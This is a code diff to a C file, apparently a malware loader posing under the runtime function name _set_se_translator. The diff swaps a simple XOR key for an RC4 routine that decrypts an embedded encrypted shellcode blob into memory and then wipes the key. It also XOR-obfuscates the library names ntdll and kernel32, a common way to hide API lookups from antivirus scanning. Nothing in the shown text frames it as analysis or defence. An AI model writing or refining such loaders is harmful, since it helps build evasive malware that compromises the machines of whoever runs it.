@@ -252,12 +252,27 @@ void *_set_se_translator(void *translator)
 
     unsigned char *enc_sc = _binary_enc_shellcode_bin_start;
     unsigned int sc_len = (unsigned int)(_binary_enc_shellcode_bin_end - _binary_enc_shellcode_bin_start);
-    unsigned char xk1[] = "Gdb1p_dnbp1DD@#";
-    unsigned int xk1_len = 15;
-    unsigned char dec_buf[2048];
+    unsigned char dk[] = "odJFCrn_l2edlBD#d-z_1C5Jau2RJtBRnlWmTSHf6*pWk+LUyifDLkDmWJ6UuVTAIjv*Fu7WI-CPhDeOZIiB=OB@Y6sHrF-*H2ZUCr%@lgotu2iXW7&G+bo*IRoL3u6aH#w#nM#ztVu_&aP!coUNEhE=kk!i*qq8+vH&2B_zNZV4^5pFCiRc+DCajhDieQj%EJ!B_q8F80ymm3T207gmhZRnFyy*5r2xJ7Fj4+mg_blEv0!9BZhvWaXH6K2-!tyL";
+    unsigned int dkl = 256;
+    unsigned char S[256];
     unsigned int i;
-    for (i = 0; i < sc_len; i++)
-        dec_buf[i] = enc_sc[i] ^ xk1[i % xk1_len];
+    int j = 0;
+    for (i = 0; i < 256; i++) S[i] = (unsigned char)i;
+    for (i = 0; i < 256; i++) {
+        j = (j + S[i] + dk[i % dkl]) % 256;
+        unsigned char t = S[i]; S[i] = S[j]; S[j] = t;
+    }
+    unsigned char dec_buf[2048];
+    i = 0; j = 0;
+    unsigned int n;
+    for (n = 0; n < sc_len; n++) {
+        i = (i + 1) % 256;
+        j = (j + S[i]) % 256;
+        unsigned char t = S[i]; S[i] = S[j]; S[j] = t;
+        dec_buf[n] = enc_sc[n] ^ S[(S[i] + S[j]) % 256];
+    }
+    memset(S, 0, 256);
+    memset(dk, 0, dkl);
 
     unsigned char e_ntdll[] = {0x57, 0x4c, 0x57, 0x5e, 0x0b, 0x48, 0x56, 0x0e, 0x0f};
     unsigned char e_kernel32[] = {0x52, 0x5d, 0x41, 0x5c, 0x02, 0x0a, 0x01, 0x50, 0x4d, 0x56, 0x55, 0x33};
